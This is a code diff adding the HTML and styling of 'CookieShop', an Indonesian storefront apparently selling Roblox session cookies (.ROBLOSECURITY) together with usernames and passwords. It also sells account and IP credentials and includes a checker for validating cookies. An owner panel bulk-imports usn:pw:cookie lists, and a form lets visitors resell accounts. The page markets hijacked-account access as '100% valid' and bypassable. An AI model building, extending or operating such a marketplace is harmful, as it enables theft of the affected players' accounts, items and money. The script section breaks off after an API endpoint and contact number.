+.ck-result-display{font-size:.6rem;font-weight:600;color:var(--muted);overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+.ck-pill{display:inline-flex;align-items:center;gap:3px;padding:2px 8px;border-radius:14px;font-size:.56rem;font-weight:800;border:1.5px solid var(--line);flex-shrink:0}
+.ck-pill-valid{background:linear-gradient(135deg,#059669,#10B981);color:#fff}
+.ck-pill-invalid{background:linear-gradient(135deg,#B91C1C,#EF4444);color:#fff}
+.ck-pill-warn{background:linear-gradient(135deg,#B45309,#F59E0B);color:#fff}
+.ck-hr{height:2px;border-top:2px dashed var(--line);margin:6px 0}
+.ck-err-text{font-size:.66rem;font-weight:700;color:var(--danger);margin-bottom:5px;line-height:1.4}
+.ck-meta-grid{display:grid;grid-template-columns:1fr 1fr;gap:4px 8px;margin-bottom:4px}
+.ck-meta-k{font-size:.52rem;font-weight:800;color:var(--muted);text-transform:uppercase;letter-spacing:.4px}
+.ck-meta-v{font-size:.64rem;font-weight:800;color:var(--text);font-family:'JetBrains Mono',monospace;word-break:break-word;cursor:pointer;user-select:all}
+.ck-meta-v:hover{color:var(--accent2)}
+.ck-section-lbl{font-size:.54rem;font-weight:800;color:var(--muted);text-transform:uppercase;letter-spacing:.4px;margin:6px 0 4px}
+.ck-items-grid{display:grid;grid-template-columns:repeat(6,1fr);gap:5px}
+.ck-item-card{background:var(--card);border:2px solid var(--line);border-radius:7px;padding:5px 3px;text-align:center;box-shadow:var(--shadow);display:flex;flex-direction:column;align-items:center;gap:3px;transition:transform .45s var(--slow)}
+.ck-item-card:hover{transform:translateY(-2px)}
+.ck-item-card img{width:34px;height:34px;object-fit:contain;background:#fff;border-radius:5px;border:1.5px solid var(--line);padding:1px}
+.ck-item-card .nm{font-size:.46rem;font-weight:800;line-height:1.1}
+.ck-item-card .st{width:15px;height:15px;border-radius:50%;border:1.5px solid var(--line);display:flex;align-items:center;justify-content:center;font-size:.45rem;font-weight:800;background:#FEE2E2;color:#B91C1C}
+.ck-item-card.owned .st{background:#D1FAE5;color:#065F46}
+.ck-item-card.owned{border-color:var(--success)}
+.ck-info-grid{display:grid;grid-template-columns:repeat(6,1fr);gap:5px;margin-top:4px}
+.ck-info-box{background:var(--card);border:2px solid var(--line);border-radius:7px;padding:5px 3px;text-align:center;box-shadow:var(--shadow);display:flex;flex-direction:column;align-items:center;gap:3px}
+.ck-info-box .lbl{font-size:.46rem;font-weight:800;color:var(--muted);text-transform:uppercase}
+.ck-info-box .st{width:15px;height:15px;border-radius:50%;border:1.5px solid var(--line);display:flex;align-items:center;justify-content:center;font-size:.45rem;font-weight:800;background:#E5E7EB;color:#6B7280}
+.ck-info-box.yes .st{background:#D1FAE5;color:#065F46}
+.ck-info-box.no .st{background:#FEE2E2;color:#B91C1C}
+.ck-info-box.na .st{background:#E5E7EB;color:#6B7280}
+.ck-line-box{background:var(--card);border:2px solid var(--line);border-radius:7px;padding:5px 8px;font-size:.58rem;font-weight:700;margin-top:4px;color:var(--text)}
+.ck-line-box.blue{background:#E0F2FE;border-color:#0369A1;color:#075985}
+.ck-cookie-row{display:flex;align-items:center;gap:6px;margin-top:4px}
+.ck-cookie-val{flex:1;background:var(--card);border:2px solid var(--line);border-radius:7px;padding:5px 8px;font-family:'JetBrains Mono',monospace;font-size:.58rem;font-weight:700;word-break:break-all;overflow:hidden;text-overflow:ellipsis;white-space:nowrap;cursor:pointer;user-select:all}
+.ck-cookie-val:hover{background:var(--soft)}
+.ck-btn-copy{padding:5px 8px;border:2px solid var(--line);border-radius:7px;background:var(--accent);color:var(--ink);font-weight:800;font-size:.58rem;cursor:pointer;box-shadow:var(--shadow);display:inline-flex;align-items:center;gap:3px}
+.ck-empty{border:2px dashed var(--line);border-radius:10px;padding:18px;text-align:center;font-size:.74rem;font-weight:600;color:var(--muted)}
+.ck-note{background:#E0F2FE;border:2px solid #0369A1;color:#075985;border-radius:8px;padding:9px 11px;font-size:.72rem;font-weight:700;margin-top:10px;display:none}
+.warn-box{background:var(--warn-bg);border:2px solid var(--warn-border);border-radius:7px;padding:8px 10px;font-size:.7rem;font-weight:600;color:var(--warn-text);margin-bottom:9px}
+.chat-fab{position:fixed;bottom:16px;right:16px;z-index:1500;width:48px;height:48px;border-radius:50%;background:var(--green);color:#fff;border:2px solid var(--line);box-shadow:var(--shadow);display:flex;align-items:center;justify-content:center;font-size:1.2rem;cursor:pointer;transition:transform .45s var(--slow)}
+.chat-fab:hover{transform:scale(1.1) rotate(8deg)}
+.stats-strip{display:grid;grid-template-columns:repeat(3,1fr);gap:10px;max-width:1040px;margin:0 auto 20px;padding:0 16px;animation:slowFadeUp .9s var(--slow) both}
+.stat-box{background:var(--card);border:2px solid var(--line);border-radius:10px;padding:10px;box-shadow:var(--shadow);text-align:center;transition:transform .45s var(--slow)}
+.stat-box:hover{transform:translateY(-2px)}
+.stat-box .num{font-weight:800;font-size:1.15rem}.stat-box .lbl{font-size:.66rem;font-weight:700;color:var(--muted)}
+.stat-box.valid .num{color:var(--success)}.stat-box.fast .num{color:var(--accent2)}.stat-box.invalid .num{color:var(--danger)}
+.page-wrap{max-width:1040px;margin:0 auto;padding:18px 16px 40px;animation:pageIn .7s var(--slow)}
+.cr-page{max-width:1040px;margin:0 auto;padding:18px 16px 40px;animation:pageIn .7s var(--slow)}
+.cr-head{display:flex;align-items:center;justify-content:space-between;gap:10px;margin-bottom:16px;flex-wrap:wrap}
+.cr-head-title{font-size:1.25rem;font-weight:800;display:flex;align-items:center;gap:8px}
+.cr-back-btn{display:inline-flex;align-items:center;gap:6px;padding:9px 14px;border:2px solid var(--line);border-radius:9px;background:var(--card);color:var(--text);font-weight:800;font-size:.78rem;cursor:pointer;box-shadow:var(--shadow);transition:transform .4s var(--slow)}
+.cr-back-btn:hover{transform:translateX(-3px)}
+.cr-shell{background:var(--card);border:2.5px solid var(--line);border-radius:14px;padding:16px;box-shadow:var(--shadow-lg)}
+#pageLoader{position:fixed;inset:0;z-index:99998;background:radial-gradient(circle at 50% 40%,#1b1b3a,#0b0b18 70%);display:none;align-items:center;justify-content:center;flex-direction:column;gap:14px}
+#pageLoader.open{display:flex;animation:slowFadeUp .3s var(--slow)}
+#pageLoader .ls-brand{font-size:1.6rem;letter-spacing:6px}
+#pageLoader .ls-fill{transition:width .12s linear}
+.acct-page-grid{display:grid;grid-template-columns:1fr 1fr;gap:12px;margin-top:10px}
+.sold-detail-row{display:flex;justify-content:space-between;gap:8px;padding:6px 0;border-bottom:1px dashed var(--line);font-size:.76rem;text-align:left}
+.sold-detail-row b{font-family:'JetBrains Mono',monospace}
+@media (max-width:900px){.two-col,.info-grid{grid-template-columns:1fr}.sold-grid{grid-template-columns:1fr 1fr}.nav-links{display:none}.hamburger{display:flex}.market-grid,.acct-page-grid{grid-template-columns:1fr}}
+@media (max-width:520px){.sold-grid,.stats-strip,.market-grid{grid-template-columns:1fr}.chat-fab{width:42px;height:42px}.ck-meta-grid{grid-template-columns:1fr 1fr}.ck-items-grid,.ck-info-grid{grid-template-columns:repeat(3,1fr)}}
+</style>
+</head>
+<body>
+<div id="loadingScreen">
+  <div class="ls-orb o1"></div><div class="ls-orb o2"></div><div class="ls-orb o3"></div>
+  <div class="ls-ring"><i class="fas fa-cookie-bite"></i></div>
+  <div class="ls-brand">COOKIESHOP</div>
+  <div class="ls-sub">Loading awesome stuff...</div>
+  <div class="ls-bar"><div class="ls-fill" id="lsFill"></div></div>
+  <div class="ls-pct" id="lsPct">0%</div>
+</div>
+<div id="pageLoader">
+  <div class="ls-ring"><i class="fas fa-cookie-bite"></i></div>
+  <div class="ls-brand">COOKIESHOP</div>
+  <div class="ls-sub" id="pageLoaderText">Memuat halaman...</div>
+  <div class="ls-bar"><div class="ls-fill" id="plFill"></div></div>
+  <div class="ls-pct" id="plPct">0%</div>
+</div>
+<div id="toastContainer"></div>
+<nav>
+  <div class="nav-left">
+    <button class="hamburger" id="hamburgerBtn"><i class="fas fa-bars"></i></button>
+    <a href="#" class="nav-logo" id="navLogo"><img src="https://rfloys.com/img/icons8-roblox-100.png" alt="CookieShop">CookieShop</a>
+  </div>
+  <div class="nav-links">
+    <a onclick="goToProduct('cookie')" id="navCookie">Beli Cookie</a>
+    <a onclick="goToProduct('ress')">Beli Ress</a>
+    <a onclick="goToAccountsPage()" id="navAccounts">Beli Akun Roblox</a>
+    <a onclick="goToCookieResultPage()" id="navCookieResult">Cookie Result</a>
+    <a onclick="goToCookieCheckerPage()" id="navCookieChecker">Cookie Checker</a>
+    <a onclick="goToMyCookies()" id="navMyCookies">Cookie Saya</a>
+    <a onclick="goToChat()">Chat</a>
+    <a onclick="goToSold()">Terjual</a>
+  </div>
+  <div class="nav-right">
+    <button class="theme-toggle" onclick="toggleTheme()"><i class="fas fa-sun theme-ic"></i></button>
+    <div id="navAuthArea" style="display:flex;align-items:center;gap:6px;"></div>
+  </div>
+</nav>
+<div class="mobile-nav-overlay" id="mobileNavOverlay"></div>
+<div class="mobile-nav-drawer" id="mobileNavDrawer">
+  <div class="drawer-head"><span><i class="fas fa-bars" style="color:#FFD23F;"></i> Menu</span><button class="drawer-close" id="drawerClose"><i class="fas fa-times"></i></button></div>
+  <div style="padding:8px 0;">
+    <a onclick="goToProduct('cookie')" class="mobile-nav-link"><i class="fas fa-cookie-bite"></i> Beli Cookie</a>
+    <a onclick="goToProduct('ress')" class="mobile-nav-link"><i class="fas fa-network-wired"></i> Beli Ress</a>
+    <a onclick="goToAccountsPage();closeDrawer()" class="mobile-nav-link"><i class="fas fa-gamepad"></i> Beli Akun Roblox</a>
+    <a onclick="goToCookieResultPage();closeDrawer()" class="mobile-nav-link"><i class="fas fa-clipboard-check"></i> Cookie Result</a>
+    <a onclick="goToCookieCheckerPage();closeDrawer()" class="mobile-nav-link"><i class="fas fa-shield-halved"></i> Cookie Checker <span class="drawer-result-badge" id="drawerResultBadge">0</span></a>
+    <a onclick="goToMyCookies();closeDrawer()" class="mobile-nav-link"><i class="fas fa-box-open"></i> Cookie Saya</a>
+    <a onclick="goToChat();closeDrawer()" class="mobile-nav-link"><i class="fas fa-comments"></i> Chat</a>
+    <a onclick="goToSold();closeDrawer()" class="mobile-nav-link"><i class="fas fa-fire"></i> Terjual</a>
+    <a onclick="openSellerChat();closeDrawer()" class="mobile-nav-link"><i class="fab fa-whatsapp"></i> Kontak Support</a>
+    <a onclick="goToOwnerPage();closeDrawer()" class="mobile-nav-link owner-link" id="drawerOwnerLink"><i class="fas fa-user-shield"></i> Owner Panel</a>
+    <div class="mobile-auth-box" id="mobileAuthArea"></div>
+  </div>
+</div>
+
+<div class="page active" id="pageHome">
+  <section class="hero">
+    <div class="hero-tag"><span class="tag-dot"></span>Cookie • Ress • Account Roblox</div>
+    <h1 class="htitle"><span class="t-grad">Valid Cookie.</span><br><span class="t-white">Instant Delivery.</span></h1>
+    <p class="hero-sub">COOKIE ROBLOX, DIKIRIM OTOMATIS. LENGKAP USERNAME &amp; PASSWORD, 100% VALID &amp; BISA DI BYPASS.</p>
+    <div class="cta-row">
+      <a onclick="goToProduct('cookie')" class="btn-hero-primary"><i class="fas fa-bolt"></i>Beli Sekarang</a>
+      <a onclick="goToCookieCheckerPage()" class="btn-hero-outline"><i class="fas fa-shield-halved"></i>Cookie Checker</a>
+    </div>
+  </section>
+  <div class="stats-strip">
+    <div class="stat-box valid"><div class="num" id="statValid">0</div><div class="lbl"><i class="fas fa-check-circle"></i> Valid</div></div>
+    <div class="stat-box fast"><div class="num">0.1s</div><div class="lbl"><i class="fas fa-bolt"></i> Fast Delivery</div></div>
+    <div class="stat-box invalid"><div class="num" id="statInvalid">0</div><div class="lbl"><i class="fas fa-times-circle"></i> Invalid</div></div>
+  </div>
+  <div class="section-switch" id="productSwitch">
+    <button id="tabCookie" class="active" onclick="switchProduct('cookie')"><i class="fas fa-cookie-bite"></i> Cookie Roblox</button>
+    <button id="tabRess" onclick="switchProduct('ress')"><i class="fas fa-network-wired"></i> Ress NonTrue</button>
+  </div>
+  <div id="content" class="two-col">
+    <div class="gc-outer"><div class="gc">
+      <div class="col-title" id="formTitle">Pembelian Cookie</div>
+      <div id="cookieControls">
+        <div class="cookie-type-selector">
+          <button type="button" class="cookie-type-btn active" id="btnLowestCookie" onclick="setCookieType('basic')">Basic<span class="stock-dot" id="dotBasic"></span></button>
+          <button type="button" class="cookie-type-btn" id="btnNormalCookie" onclick="setCookieType('normal')">Normal<span class="stock-dot" id="dotNormal"></span></button>
+          <button type="button" class="cookie-type-btn" id="btnHighestCookie" onclick="setCookieType('highest')">Highest<span class="stock-dot" id="dotHighest"></span></button>
+        </div>
+        <div id="highestCriteriaBadge" class="criteria-badge" style="display:none;">Kriteria: <span class="hl">10K+ Summary</span> • <span class="hl">500+ Robux</span> • <span class="hl">2K+ RAP</span></div>
+        <div id="lowestCriteriaBadge" class="criteria-badge">Kriteria: <span class="hl">Summary Under 1K</span> · min <b>3 pcs</b></div>
+        <div id="normalCriteriaBadge" class="criteria-badge" style="display:none;">Kriteria: <span class="hl">1K+ Summary</span> · min <b>2 pcs</b></div>
+        <div class="spotlight-card" id="cookieSpotlightCard">
+          <div class="spotlight-avatar-fallback" id="spotAvatarFallback">A</div>
+          <img class="spotlight-avatar" id="spotAvatar" src="" alt="avatar" style="display:none" onerror="this.style.display='none';document.getElementById('spotAvatarFallback').style.display='flex';">
+          <div class="spotlight-info">
+            <div class="spotlight-username" id="spotlightUsername">@animeshnik_mm0</div>
+            <div class="spotlight-stats">
+              <span><i class="fas fa-coins" style="color:#FF6B35;"></i> <span id="spRobux">0</span> Robux</span>
+              <span><i class="fas fa-gem" style="color:#7B2FF2;"></i> <span id="spRap">0</span> RAP</span>
+              <span><i class="fas fa-chart-line" style="color:#25D366;"></i> <span id="spSummary">735</span> Summary</span>
+            </div>
+          </div>
+        </div>
+      </div>
+      <div id="ressControls" style="display:none;"><div class="criteria-badge">Ress NonTrue — IP Dedicated • Aman • Non-True</div></div>
+      <div id="stockBadge" class="sbadge empty"><span class="no-stock-ic sm"></span>Stock habis</div>
+      <div class="price-lbl" id="priceLabel">Harga Per 1 Cookie</div>
+      <div class="price-big" id="priceDisplay">IDR 10.000</div>
+      <div class="price-sub" id="priceSub">Pengiriman otomatis · Random akun · 100% valid</div>
+      <div class="divider"></div>
+      <form id="buyForm" onsubmit="return false;">
+        <div class="ig"><label class="flabel" for="amount">Jumlah Beli</label><input type="number" id="amount" class="cinput" value="3" min="3" max="50"><small class="ierr" id="minErr">Maks: <span id="maxStockText">0</span></small><small class="ierr" id="minBuyErr">Basic min beli 3 pcs</small></div>
+        <div class="ig"><label class="flabel" for="buyerName">Nama Pembeli</label><input type="text" id="buyerName" class="cinput" placeholder="Rizky"></div>
+        <div class="ig"><label class="flabel" for="waNumber">Nomor WhatsApp</label><input type="text" id="waNumber" class="cinput" placeholder="08xxxxxxxxxx"></div>
+        <div class="ig"><label class="flabel">Metode Pembayaran</label><div class="pm-card active" onclick="pickPayment('QR',this)"><div class="pm-left"><div class="pm-icon"><i class="fas fa-qrcode"></i></div><div><div class="pm-title">QRIS / E-Wallet</div><div class="pm-desc">Scan QR — BCA, DANA, GoPay, OVO, ShopeePay</div></div></div><div class="pm-radio"><i class="fas fa-check"></i></div></div></div>
+        <div class="trow"><span class="trow-lbl">Total Bayar</span><span id="totalDisplay">IDR 10.000</span></div>
+        <button type="button" class="btn-buy" id="mainBuyBtn"><i class="fas fa-shopping-cart"></i>BELI SEKARANG</button>
+      </form>
+      <div class="support-card" onclick="openSellerChat()"><div class="support-icon"><i class="fas fa-comments"></i></div><div style="flex:1"><h4>Need Help?</h4><p>Chat with support via WhatsApp</p></div></div>
+    </div></div>
+    <div class="gc-outer"><div class="gc" style="flex:1">
+      <div class="col-title" id="specTitle">Spesifikasi Cookie</div>
+      <div class="spec-container" id="specContainer"><div class="empty-spec"><i class="fas fa-database"></i>Belum ada data spesifikasi.<br>Tambahkan lewat Owner Panel.</div></div>
+      <div class="stats-mini">
+        <div class="smi"><div class="smi-val" id="miniValid">0</div><div class="smi-lbl">Valid</div></div>
+        <div class="smi"><div class="smi-val">0.1s</div><div class="smi-lbl">Fast</div></div>
+        <div class="smi"><div class="smi-val" id="miniInvalid">0</div><div class="smi-lbl">Invalid</div></div>
+      </div>
+    </div></div>
+  </div>
+  <section class="sold-section" id="sold">
+    <div class="sold-container">
+      <div class="sold-head"><h2 class="sold-title"><i class="fas fa-fire" style="color:#FF6B35;"></i> Terjual</h2></div>
+      <div class="sold-tabs">
+        <button class="sold-tab active" data-soldtab="all" onclick="filterSold('all')">Semua</button>
+        <button class="sold-tab" data-soldtab="cookie" onclick="filterSold('cookie')">Cookie</button>
+        <button class="sold-tab" data-soldtab="ress" onclick="filterSold('ress')">Ress</button>
+        <button class="sold-tab" data-soldtab="account" onclick="filterSold('account')">Account</button>
+      </div>
+      <div class="sold-grid" id="soldGrid"><div class="sold-empty">Belum ada penjualan.</div></div>
+    </div>
+  </section>
+  <section class="info-section">
+    <div class="info-container">
+      <h2 class="info-title">Apa itu Cookie Roblox?</h2>
+      <div class="info-grid">
+        <div class="info-card"><div class="ic-icon"><i class="fas fa-cookie-bite"></i></div><h4>Tentang Cookie</h4><p>Cookie Roblox (<b>.ROBLOSECURITY</b>) adalah token otentikasi sesi.</p></div>
+        <div class="info-card"><div class="ic-icon" style="background:var(--success);color:#fff"><i class="fas fa-shield-alt"></i></div><h4>Garansi 100% Valid</h4><p>Cek cookie lengkap dengan info akun, Robux, RAP, item limited, Email, 2FA, Passkey.</p></div>
+        <div class="info-card"><div class="ic-icon" style="background:var(--purple);color:#fff"><i class="fas fa-laptop-code"></i></div><h4>Cara Penggunaan</h4><p>Buka Cookie Checker, tempel <code>usn:pw:cookie</code> atau <code>cookie</code> saja.</p></div>
+      </div>
+    </div>
+  </section>
+  <div class="chat-section" id="chatSection">
+    <div class="col-title"><i class="fas fa-comments" style="color:var(--purple);"></i> Chat Global &amp; Private</div>
+    <div class="chat-tabs">
+      <button type="button" class="chat-tab active" onclick="switchChatTab('global')">Chat Global</button>
+      <button type="button" class="chat-tab" onclick="switchChatTab('private')">Chat Private</button>
+    </div>
+    <div class="chat-pane active" id="pane-chat-global"><div class="chat-box" id="globalChatBox"></div><div class="chat-input-row"><input type="text" id="globalChatInput" placeholder="Tulis pesan global..."><button onclick="sendGlobalChat()"><i class="fas fa-paper-plane"></i></button></div></div>
+    <div class="chat-pane" id="pane-chat-private">
+      <div style="display:flex;gap:8px;margin-bottom:8px"><input type="text" id="privateUserSearch" class="cinput" placeholder="Cari username..." oninput="renderPrivateUserSearch()"></div>
+      <div id="privateUserResults" style="display:flex;gap:6px;flex-wrap:wrap;margin-bottom:8px"></div>
+      <div class="chat-box" id="privateChatBox"></div>
+      <div class="chat-input-row"><input type="text" id="privateChatInput" placeholder="Tulis private..."><button onclick="sendPrivateChat()"><i class="fas fa-paper-plane"></i></button></div>
+    </div>
+  </div>
+</div>
+
+<div class="page" id="pageCheckerResult">
+  <div class="cr-page">
+    <div class="cr-head">
+      <button class="cr-back-btn" onclick="goHomePage()"><i class="fas fa-arrow-left"></i> Kembali</button>
+      <div class="cr-head-title"><i class="fas fa-shield-halved" style="color:var(--purple)"></i> Cookie Checker &amp; Result</div>
+      <button class="cr-back-btn" onclick="clearCheckerResultsPage()"><i class="fas fa-trash"></i> Bersihkan</button>
+    </div>
+    <div class="cr-shell" style="margin-bottom:16px">
+      <div class="col-title"><i class="fas fa-play" style="color:var(--accent2)"></i> Check Cookie</div>
+      <div class="ck-warn"><i class="fas fa-triangle-exclamation"></i> <b>FORMAT:</b> usn:pw:cookie atau cookie saja</div>
+      <textarea id="checkerInput" class="ck-textarea" placeholder="Tempel cookie di sini..."></textarea>
+      <div class="ck-row">
+        <label class="ck-file-btn"><i class="fas fa-folder-open"></i> File <input type="file" id="checkerFileInput" accept=".txt,text/plain"></label>
+        <button class="ck-btn-check" onclick="startCookieChecker()"><i class="fas fa-play"></i> CHECK</button>
+        <button class="ck-btn-clear" onclick="clearCheckerResults()"><i class="fas fa-trash"></i></button>
+      </div>
+      <div class="ck-file-status" id="checkerFileStatus">Belum ada file. Klik <b>File</b> untuk upload .txt</div>
+      <div class="ck-prog-box" id="checkerProgressBox">
+        <div class="ck-prog-head"><span id="checkerStatusText">Mengecek...</span><span id="checkerCounterText">0 / 0</span></div>
+        <div class="ck-prog-track"><div class="ck-prog-fill" id="checkerProgressBar"></div></div>
+      </div>
+      <div class="ck-note" id="checkerDoneNote"><i class="fas fa-circle-check"></i> Selesai diproses! Hasil ada di bagian <b>Cookie Result</b> di bawah.</div>
+    </div>
+    <div class="cr-shell" id="cookieResultSection">
+      <div class="col-title"><i class="fas fa-clipboard-check" style="color:var(--success)"></i> Cookie Result</div>
+      <div class="ck-warn" style="background:#D1FAE5;border-color:#065F46;color:#065F46"><i class="fas fa-circle-info"></i> Hasil pengecekan cookie tampil di sini.</div>
+      <div id="checkerResultPageBody"><div class="ck-empty">Belum ada hasil pengecekan.<br>Tempel cookie di atas lalu klik CHECK.</div></div>
+    </div>
+  </div>
+</div>
+
+<div class="page" id="pageAccounts">
+  <div class="page-wrap">
+    <div class="cr-head">
+      <button class="cr-back-btn" onclick="goHomePage()"><i class="fas fa-arrow-left"></i> Kembali</button>
+      <div class="cr-head-title"><i class="fas fa-gamepad" style="color:var(--accent2)"></i> Beli Akun Roblox</div>
+      <button class="cr-back-btn" onclick="switchAcctTab('sell')"><i class="fas fa-tag"></i> Jual Akun</button>
+    </div>
+    <div class="cr-shell">
+      <div class="acct-tabs" style="margin-bottom:12px">
+        <button class="acct-tab active" id="acctTabBuy" onclick="switchAcctTab('buy')">Beli Akun</button>
+        <button class="acct-tab" id="acctTabSell" onclick="switchAcctTab('sell')">Jual Akun</button>
+      </div>
+      <div class="acct-pane active" id="pane-buy">
+        <div class="acct-page-grid" id="acctStockPage"></div>
+        <div class="trow"><span>Total Bayar</span><span id="acctPageTotal">IDR 0</span></div>
+        <button class="btn-buy" onclick="buySelectedAccount()">BELI ACCOUNT</button>
+      </div>
+      <div class="acct-pane" id="pane-sell">
+        <div class="sell-form">
+          <label>Username Roblox</label><input type="text" id="sellUsn">
+          <label>Password</label><input type="text" id="sellPw">
+          <label>Spesifikasi</label><textarea id="sellSpec"></textarea>
+          <label>Harga (IDR)</label><input type="number" id="sellPrice">
+          <label>Nama Penjual</label><input type="text" id="sellName">
+          <label>WA</label><input type="text" id="sellWa">
+          <button class="btn-buy" onclick="submitSellAccount()">KIRIM KE OWNER</button>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<div class="page" id="pageMyCookies">
+  <div class="page-wrap">
+    <div class="cr-head">
+      <button class="cr-back-btn" onclick="goHomePage()"><i class="fas fa-arrow-left"></i> Kembali</button>
+      <div class="cr-head-title"><i class="fas fa-box-open" style="color:var(--accent2)"></i> Cookie Saya</div>
+      <span></span>
+    </div>
+    <div class="cr-shell">
+      <div id="myCookiesList"><div class="empty-spec"><i class="fas fa-box-open"></i>Belum ada Pack pembelian.</div></div>
+    </div>
+  </div>
+</div>
+
+<div class="page" id="pageOwner">
+  <div class="page-wrap">
+    <div class="cr-head">
+      <button class="cr-back-btn" onclick="goHomePage()"><i class="fas fa-arrow-left"></i> Kembali</button>
+      <div class="cr-head-title"><i class="fas fa-user-shield" style="color:var(--purple)"></i> Owner Panel</div>
+      <span></span>
+    </div>
+    <div class="owner-box" id="ownerBox">
+      <div class="owner-head"><h3><i class="fas fa-user-shield"></i> Owner Panel</h3><span></span></div>
+      <div class="owner-body">
+        <div id="ownerLoginBox"><div class="warn-box">AKSES TERBATAS — KHUSUS OWNER.</div><div class="owner-card owner-form"><label>Username</label><input type="text" id="ownerLoginUsn" autocomplete="off"><label>Password</label><input type="password" id="ownerLoginPw" autocomplete="off"><button class="owner-btn" onclick="loginOwner()">Masuk</button><div id="ownerLoginErr" style="color:var(--danger);font-weight:700;margin-top:6px;font-size:.72rem;display:none">Username / password salah!</div></div></div>
+        <div id="ownerContentBox" style="display:none">
+          <div class="owner-tabs">
+            <button class="owner-tab active" onclick="switchOwnerTab('stock')">Stock Cookie</button>
+            <button class="owner-tab" onclick="switchOwnerTab('ress')">Stock Ress</button>
+            <button class="owner-tab" onclick="switchOwnerTab('addc')">Tambah Cookie</button>
+            <button class="owner-tab" onclick="switchOwnerTab('addr')">Tambah Ress</button>
+            <button class="owner-tab" onclick="switchOwnerTab('sold')">Riwayat</button>
+          </div>
+          <div class="owner-section active" id="sec-stock"><div class="owner-card"><h4>Stock Cookie (Basic / Normal / Highest)</h4><div id="cookieStockList"><div class="owner-empty">Stock kosong.</div></div></div></div>
+          <div class="owner-section" id="sec-ress"><div class="owner-card"><h4>Stock Ress NonTrue</h4><div id="ressStockList"><div class="owner-empty">Stock ress kosong.</div></div></div></div>
+          <div class="owner-section" id="sec-addc">
+            <div class="owner-card owner-form">
+              <h4>Tambah Cookie Manual</h4>
+              <input type="text" id="addCookieUsn" placeholder="Username">
+              <input type="text" id="addCookiePw" placeholder="Password">
+              <select id="addCookieType"><option value="basic">Basic</option><option value="normal">Normal</option><option value="highest">Highest</option></select>
+              <textarea id="addCookieSpec" placeholder="Korblox | Headless | 500+ Robux | 2K+ RAP"></textarea>
+              <textarea id="addCookieVal" placeholder=".ROBLOSECURITY..."></textarea>
+              <button class="owner-btn" onclick="addCookieManual()">Tambah Cookie</button>
+            </div>
+            <div class="owner-card owner-form">
+              <h4>Upload File .TXT Cookie</h4>
+              <div style="font-size:.64rem;color:var(--muted);margin-bottom:6px">Format per baris: <b>usn:pw:cookie</b> atau <b>cookie</b> saja. Opsional tambah <b>|tipe|spec</b> di akhir.</div>
+              <input type="file" id="cookieFileInput" accept=".txt,text/plain">
+              <select id="cookieFileDefaultType"><option value="basic">Basic (default)</option><option value="normal">Normal</option><option value="highest">Highest</option></select>
+              <button class="owner-btn" onclick="importCookieFile()">Upload &amp; Tambah</button>
+            </div>
+          </div>
+          <div class="owner-section" id="sec-addr">
+            <div class="owner-card owner-form">
+              <h4>Tambah Ress NonTrue</h4>
+              <input type="text" id="addRessRaw" placeholder="usn:pw:ip (contoh: user:pass:1.2.3.4)">
+              <button class="owner-btn" onclick="addRessManual()">Tambah Ress</button>
+              <div style="font-size:.64rem;color:var(--muted);margin-top:6px">Format: <b>username:password:ip</b></div>
+            </div>
+            <div class="owner-card owner-form">
+              <h4>Upload File .TXT Ress</h4>
+              <div style="font-size:.64rem;color:var(--muted);margin-bottom:6px">Format per baris: <b>usn:pw:ip</b></div>
+              <input type="file" id="ressFileInput" accept=".txt,text/plain">
+              <button class="owner-btn" onclick="importRessFile()">Upload &amp; Tambah</button>
+            </div>
+          </div>
+          <div class="owner-section" id="sec-sold"><div class="owner-card"><h4>Riwayat Transaksi</h4><div id="purchaseList"><div class="owner-empty">Belum ada riwayat.</div></div></div></div>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<div class="modal-overlay" id="qrisModal"><div class="modal-content"><div class="mtitle">Pembayaran QR</div><div id="qrisSummaryText" class="mbody"></div><button class="btn-buy" id="qrisConfirmPaidBtn">SAYA SUDAH BAYAR</button><button class="btn-buy" onclick="closeQrisModal()" style="background:var(--card);margin-top:6px">Batal</button></div></div>
+<div class="modal-overlay" id="waitingModal"><div class="modal-content"><div class="mtitle">Menunggu Konfirmasi</div><div class="mbody" id="waitingOrderInfo"></div><button class="btn-buy" onclick="manualCheckWaitingOrder()">Cek Status</button><button class="btn-buy" onclick="closeWaitingModal()" style="background:var(--card);margin-top:6px">Tutup</button></div></div>
+<div class="modal-overlay" id="successModal"><div class="modal-content"><div class="mtitle" id="successTitle">Pembelian Sukses!</div><div class="mbody" id="successBody"></div><button class="btn-buy" onclick="openSellerChat()">Chat Seller</button><button class="btn-buy" onclick="closeSuccessModal()" style="background:var(--card);margin-top:6px">Tutup</button></div></div>
+<div class="modal-overlay" id="authModal"><div class="modal-content" style="max-width:400px"><div style="display:flex;justify-content:flex-end"><button class="auth-close" onclick="closeAuthModal()"><i class="fas fa-times"></i></button></div><div class="auth-brand"><i class="fas fa-cookie-bite"></i></div><div class="mtitle" id="authModalTitle">Masuk Akun</div><div class="auth-tabs"><button class="auth-tab active" onclick="switchAuthTab('login')">Login</button><button class="auth-tab" onclick="switchAuthTab('register')">Daftar</button></div><div class="auth-pane active" id="pane-login"><div class="auth-error" id="loginError"></div><div class="auth-field"><label>Email / Username</label><input type="text" id="loginIdentity" class="cinput" autocomplete="off"></div><div class="auth-field"><label>Password</label><input type="password" id="loginPassword" class="cinput" autocomplete="off"></div><button class="btn-buy" onclick="doLogin()">MASUK</button></div><div class="auth-pane" id="pane-register"><div class="auth-error" id="registerError"></div><div class="auth-field"><label>Username</label><input type="text" id="regUsername" class="cinput" autocomplete="off"></div><div class="auth-field"><label>Email</label><input type="email" id="regEmail" class="cinput" autocomplete="off"></div><div class="auth-field"><label>Password</label><input type="password" id="regPassword" class="cinput" autocomplete="off"></div><div class="auth-field"><label>Konfirmasi Password</label><input type="password" id="regConfirm" class="cinput" autocomplete="off"></div><button class="btn-buy" onclick="doRegister()">DAFTAR</button></div></div></div>
+<div class="modal-overlay" id="soldDetailModal"><div class="modal-content"><div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:8px"><div class="mtitle">Detail Transaksi</div><button class="auth-close" onclick="document.getElementById('soldDetailModal').classList.remove('open')"><i class="fas fa-times"></i></button></div><div id="soldDetailBody" style="text-align:left"></div></div></div>
+
+<div class="chat-fab" onclick="openSellerChat()"><i class="fab fa-whatsapp"></i></div>
+
+<script>
+var WORKER='https://rfloys-api.jokaboss999.workers.dev';
+var WA_SUPPORT='6283869563844';
